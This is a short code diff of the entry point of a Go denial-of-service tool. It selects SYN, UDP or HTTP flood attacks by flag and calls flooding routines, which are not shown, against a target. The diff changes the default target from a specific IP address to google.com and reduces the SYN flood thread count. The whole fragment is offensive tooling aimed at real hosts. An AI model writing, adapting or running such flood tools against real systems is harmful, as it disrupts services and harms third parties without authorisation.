@@ -12,7 +12,7 @@ import (
 
 func main() {
 	attackmethod := flag.String("m", "SYN", "Attack method")
-	target := flag.String("t", "206.189.184.37", "Target")
+	target := flag.String("t", "google.com", "Target")
 	port := flag.Int("p", 80, "Port")
 	httpmethod := flag.String("ht", "GET", "HTTP method")
 	requests := flag.Int("r", 100, "Number of requests")
@@ -27,7 +27,7 @@ func main() {
 	} else if *attackmethod == "udp" {
 		udpFlood.DOS(*target, 6)
 	} else if *attackmethod == "SYN" {
-		synFlood.DOS(*target, *port, 4)
+		synFlood.DOS(*target, *port, 2)
 	} else {
 		print("Invalid attack type")
 		os.Exit(1)
